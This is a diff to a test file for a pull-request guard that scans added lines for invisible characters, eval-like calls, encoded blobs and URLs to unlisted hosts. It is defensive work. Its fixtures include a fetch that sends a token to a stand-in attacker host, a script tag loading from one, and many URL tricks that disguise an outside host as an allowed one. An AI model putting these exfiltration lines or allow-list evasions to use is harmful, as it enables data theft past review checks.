@@ -17,6 +17,8 @@ import {
   htmlCode,
   run,
   scanAddedLines,
+  hostsIn,
+  UNREAD,
 } from '../external-pr-guard.mjs'
 
 const ROOT = join(dirname(fileURLToPath(import.meta.url)), '..', '..')
@@ -159,7 +161,7 @@ describe('scanAddedLines', () => {
 
   it('does not report a removed or context line — paired with the added case above', () => {
     const r = scanAddedLines(diff('src/c.ts', 'plain'))
-    expect(r).toEqual({ bidi: [], zeroWidth: [], binary: [] })
+    expect(r).toEqual({ bidi: [], zeroWidth: [], binary: [], evalish: [], encoded: [], hosts: [] })
   })
 
   it('reads an added line whose content starts with "++ " as content, not as a file header', () => {
@@ -232,6 +234,127 @@ describe('scanAddedLines', () => {
     expect(scanAddedLines(diff('src/g.ts', 'a\u200Fb')).zeroWidth).toEqual([{ file: 'src/g.ts', line: 11 }])
   })
 
+  it('flags code evaluation in source, and not the same words in prose', () => {
+    for (const l of ['const f = eval(src)', 'return new Function("a", body)', 'vm.runInNewContext(code)', '(0, eval)(s)', 'eval?.(s)', 'Function("return this")()', 'const { runInThisContext } = require("vm")', 'new vm.Script(src)']) {
+      expect(scanAddedLines(diff('src/x.ts', l)).evalish, l).toEqual([{ file: 'src/x.ts', line: 11 }])
+    }
+    for (const f of ['build.gradle.kts', 'theme/Layout.vue', 'index.html']) expect(scanAddedLines(diff(f, 'eval(x)')).evalish, f).toHaveLength(1)
+    expect(scanAddedLines(diff('docs/x.md', 'never call eval(input)')).evalish).toEqual([])
+    expect(scanAddedLines(diff('src/x.ts', 'const evaluate = (x) => x')).evalish).toEqual([])
+  })
+
+  it('flags a long encoded string in any file, and not an integrity hash or a SHA-256', () => {
+    expect(scanAddedLines(diff('src/p.ts', `const p = "${'QUJD'.repeat(26)}"`)).encoded).toEqual([{ file: 'src/p.ts', line: 11 }])
+    expect(scanAddedLines(diff('data/p.json', `"${'ab12'.repeat(21)}"`)).encoded).toHaveLength(1)
+    const integrity = 'integrity: sha512-pKvURIxJVi2CgRXROh/M6pJ/UrTVRZKX+LQ+QtqJI4vBNibkPcs43bCCSIkn7JBPtCBXRDmD6IWFF51QVRr+Yg=='
+    const sha256 = 'e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855'
+    expect(scanAddedLines(diff('pnpm-lock.yaml', integrity, sha256)).encoded).toEqual([])
+  })
+
+  it('flags a URL to a host outside allowedHosts, in source only, with the host named', () => {
+    const r = scanAddedLines(diff('src/h.ts', 'fetch("https://collect.attacker.io/x?d=" + token)', 'new WebSocket(`wss://Relay.Evil.net:443`)'), CONFIG)
+    expect(r.hosts).toEqual([
+      { file: 'src/h.ts', line: 11, host: 'collect.attacker.io' },
+      { file: 'src/h.ts', line: 12, host: 'relay.evil.net' },
+    ])
+    expect(scanAddedLines(diff('docs/h.md', 'see https://collect.attacker.io'), CONFIG).hosts).toEqual([])
+  })
+
+  it('lets listed hosts through, and only them: a wildcard covers subdomains, not look-alikes', () => {
+    const ok = ['http://127.0.0.2:9', '/^https:\\/\\/tapflow\\.dev\\//', 'http://[::1]:4000', 'if (location.protocol === "https:") x', '`https://${host}/x`', 'fetch("http://localhost:4000/x", { method })', 'http://localhost:4000', 'http://LOCALHOST', 'http://127.0.0.1', 'http://192.168.0.9:4000', 'http://10.0.0.2', 'https://relay.example.com', 'https://www.tapflow.dev/x', 'http://x.invalid', '`http://localhost:${port}/x`', 'http://example.com.']
+    expect(scanAddedLines(diff('src/ok.ts', ...ok), CONFIG).hosts).toEqual([])
+    const bad = ['https://example.com.attacker.io', 'https://www.tapflow.dev.evil.io', 'https://notexample.com', 'https://raw.githubusercontent.com/x', 'http://192.169.0.1',
+      // A download from anyone's repository is the shape worth a look, so github.com is not listed.
+      'https://github.com/someone/x/releases/download/v1/a.zip']
+    expect(scanAddedLines(diff('src/bad.ts', ...bad), CONFIG).hosts.map((h) => h.host)).toEqual([
+      'example.com.attacker.io', 'www.tapflow.dev.evil.io', 'notexample.com', 'raw.githubusercontent.com', '192.169.0.1', 'github.com',
+    ])
+  })
+
+  // Each one read as an allowed host before the authority was parsed the way a URL parser does.
+  it('names the host a URL parser would connect to, not an allowed prefix of it', () => {
+    const tricks = [
+      ['https://localhost@evil.io/x', 'evil.io'],
+      ['https://user:pw@evil.io', 'evil.io'],
+      ['https://10.evil.io', '10.evil.io'],
+      ['https://192.168.evil.io', '192.168.evil.io'],
+      ['https://localhost\u0435vil.io', 'xn--localhostvil-0ck.io'],
+      ['https://example.com\u3002evil.io', 'example.com.evil.io'],
+      ['https:\\\\evil.io', 'evil.io'],
+      // The parser takes any number of slashes, and the host after the last `@` even past a quote.
+      ['fetch("https:evil.io")', 'evil.io'],
+      ['fetch("https:/evil.io")', 'evil.io'],
+      ['"https://localhost\'@evil.io"', 'evil.io'],
+      ['"https://localhost\u00a0@evil.io"', 'evil.io'],
+      ['"https://localhost\t.evil.io"', 'localhost.evil.io'],
+      // Escapes are decoded first: `fetch` gets the string after them.
+      ['"https:\\/\\/evil.io"', 'evil.io'],
+      ['"https://localhost\\x40evil.io"', 'evil.io'],
+      ['"https://localhost\\t.evil.io"', 'localhost.evil.io'],
+      ['HTTPS://EVIL.IO', 'evil.io'],
+      // Every escape a program would decode, not a chosen few.
+      ["fetch('https://localhost\\'@evil.io/x')", 'evil.io'],
+      ['"https://localhost\\n@evil.io"', 'evil.io'],
+      ['"https://localhost\\u{0040}evil.io"', 'evil.io'],
+      ['"https://localhost\\100evil.io"', 'evil.io'],
+      ['"https\\x3a//evil.io"', 'evil.io'],
+      ['"\\x68ttps://evil.io"', 'evil.io'],
+      ['"https://localhost @evil.io"', 'evil.io'],
+      ['fetch("https://a_b.evil.io/x")', 'a_b.evil.io'],
+      ['`http://evil.io:${port}/x`', 'evil.io'],
+    ]
+    const r = scanAddedLines(diff('src/t.ts', ...tricks.map(([l]) => l)), CONFIG)
+    expect(r.hosts.map((h) => h.host)).toEqual(tricks.map(([, h]) => h))
+  })
+
+  // CodeRabbit on #1374: each a URL that reached an outside host while reading as an allowed one.
+  it('reads escapes as JavaScript does, and markup as a browser does', () => {
+    // `\X2f` is not an escape: the host is `localhostx2fevil.io`. `\x2F` is, and leaves `localhost`.
+    expect(hostsIn('fetch("https://localhost\\X2fevil.io/x")')).toContain('localhostx2fevil.io')
+    expect(hostsIn('fetch("https://localhost\\x2Fevil.io/x")')).toEqual(['localhost'])
+    // In an HTML attribute `\` is literal and parsed as `/`: the browser loads collect.attacker.io.
+    const tag = '<script src="https://collect.attacker.io\\@localhost/x.js">'
+    expect(hostsIn(tag, { markup: true })).toContain('collect.attacker.io')
+    expect(scanAddedLines(diff('docs/.vitepress/theme/x.vue', tag), CONFIG).hosts.map((h) => h.host)).toEqual(['collect.attacker.io'])
+    // Raw is read only in markup: in JS this regex literal is about tapflow.dev, not a host `tapflow`.
+    expect(hostsIn('/^https:\\/\\/tapflow\\.dev\\//')).toEqual(['tapflow.dev'])
+  })
+
+  it('judges every host the parser accepts, and parses through template placeholders', () => {
+    expect(hostsIn('fetch("https://*.evil.io/x")')).toEqual(['*.evil.io'])
+    expect(scanAddedLines(diff('src/w.ts', 'fetch("https://*.example.com/x")'), CONFIG).hosts.map((h) => h.host)).toEqual(['*.example.com'])
+    expect(hostsIn("fetch(`https://localhost'@evil.io:${port}/x`)")).toContain('evil.io')
+    expect(hostsIn('fetch(`http://[2001:db8::1]:${port}/x`)')).toEqual(['[2001:db8::1]'])
+    expect(hostsIn('`https://${sub}.evil.io/x`')).toEqual(['0.evil.io'])
+  })
+
+  it('an oversized line is unread even when its scheme is spelled with escapes', () => {
+    expect(hostsIn(`${' '.repeat(8200)}"\\x68ttps://evil.io"`)).toEqual([UNREAD])
+  })
+
+  it('finds the extension of a git-quoted path', () => {
+    const d = ['diff --git "a/src/caf\\303\\251.ts" "b/src/caf\\303\\251.ts"', '--- "a/src/caf\\303\\251.ts"', '+++ "b/src/caf\\303\\251.ts"', '@@ -0,0 +1 @@', '+eval(x)', ''].join('\n')
+    expect(scanAddedLines(d).evalish).toHaveLength(1)
+  })
+
+  // Unbounded, one line of quotes after `https://` cost 42 s per 256k and could time out the job that
+  // judges every open PR. Past a bound the line is flagged, never passed.
+  it('bounds the work on hostile lines, and flags what it would not read', () => {
+    const t0 = performance.now()
+    expect(hostsIn(`https://${'"'.repeat(2_000_000)}`)).toEqual([UNREAD])
+    expect(hostsIn(`https://x${'"'.repeat(100)}`)).toEqual([UNREAD])
+    expect(hostsIn('https://x '.repeat(17))).toEqual([UNREAD])
+    expect(performance.now() - t0).toBeLessThan(1000)
+    // Paired: the same shapes under the bounds are read.
+    expect(hostsIn(`https://x${'"'.repeat(10)}`)).toEqual(['x'])
+    expect(hostsIn('https://x '.repeat(3))).toEqual(['x'])
+    expect(scanAddedLines(diff('src/l.ts', `"https://localhost/${'a'.repeat(9000)}"`), CONFIG).hosts.map((h) => h.host)).toEqual([UNREAD])
+  })
+
+  it('with no allow list, every host is unlisted — the list is what quiets them', () => {
+    expect(scanAddedLines(diff('src/h.ts', 'http://localhost')).hosts).toEqual([{ file: 'src/h.ts', line: 11, host: 'localhost' }])
+  })
+
   it('reads CRLF diffs', () => {
     const r = scanAddedLines(diff('src/d.ts', 'x\u202Ey').replaceAll('\n', '\r\n'))
     expect(r.bidi).toEqual([{ file: 'src/d.ts', line: 11 }])
@@ -276,6 +399,12 @@ describe('decide', () => {
 
   it('an invisible character is flagged, never a quiet success', () => {
     expect(decide({ ...base, unicode: { bidi: [], zeroWidth: [{ file: 'a', line: 1 }], binary: [] } })).toEqual({ state: 'success', description: 'review: invisible characters · cfg:abc1234', label: true })
+  })
+
+  it('code signals flag the PR without failing it, and count hosts once each', () => {
+    const at = (n) => Array.from({ length: n }, (_, i) => ({ file: 'a', line: i }))
+    const d = decide({ ...base, unicode: { ...base.unicode, evalish: at(1), encoded: at(2), hosts: [{ file: 'a', line: 1, host: 'x.io' }, { file: 'b', line: 2, host: 'x.io' }, { file: 'b', line: 3, host: 'y.io' }] } })
+    expect(d).toEqual({ state: 'success', description: 'review: code evaluation, long encoded string, 2 unlisted host(s) · cfg:abc1234', label: true })
   })
 
   it('keeps every description within the status API limit of 140 characters', () => {
@@ -443,6 +572,15 @@ describe('run', () => {
     const w = f.writes()
     expect(w).toHaveLength(1)
     expect(w[0].some((x) => x.includes('/issues/21/labels'))).toBe(true)
+  })
+
+  it('passes the allow list to the scan and names each unlisted host in the summary', () => {
+    const d = ['diff --git a/src/a.ts b/src/a.ts', '--- a/src/a.ts', '+++ b/src/a.ts', '@@ -0,0 +1,2 @@', '+fetch("https://drop.attacker.io/</code>")', '+fetch("http://localhost:4000")', ''].join('\n')
+    const f = fakeGh({ prs: [fork(22, 'ppp')], files: { 22: [{ filename: 'src/a.ts' }] }, diffs: { 22: d } })
+    const report = run(opts(f.gh))
+    expect(field(statusWrite(f.writes()), 'description')).toBe('review: 1 unlisted host(s) · cfg:abc1234')
+    expect(report).toContain('unlisted host <code>drop.attacker.io</code>')
+    expect(report).not.toContain('localhost')
   })
 
   it('returns a summary whose PR-derived text cannot break out of its markup', () => {
